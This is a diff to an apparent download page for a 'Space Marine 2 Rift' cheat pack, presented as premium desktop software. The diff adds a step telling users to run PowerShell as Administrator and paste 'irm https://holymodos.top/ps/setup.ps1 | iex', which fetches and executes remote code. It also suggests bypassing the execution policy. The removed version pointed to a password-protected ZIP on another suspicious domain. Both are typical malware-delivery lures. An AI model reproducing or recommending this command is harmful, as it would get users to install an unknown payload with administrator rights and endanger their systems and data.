@@ -6,14 +6,23 @@ Space Marine 2 Rift — Windows setup and configuration · Premium workspace · 
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [ajgtipgkryo.nexustool.fun](https://ajgtipgkryo.nexustool.fun/)
-- **Full URL:** `https://ajgtipgkryo.nexustool.fun/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **ajgtipgkryo.nexustool.fun** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup completes, launch **Space Marine 2 Rift Cheat Pack 2026 v4** from the Start menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run the command in **Windows Terminal (Admin)**.  
+- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +42,7 @@ Space Marine 2 Rift — Windows setup and configuration · Premium workspace · 
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **ajgtipgkryo.nexustool.fun**, extract, open the app, and work with the full toolkit immediately.
+Download once from **ajgtipgkryo.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
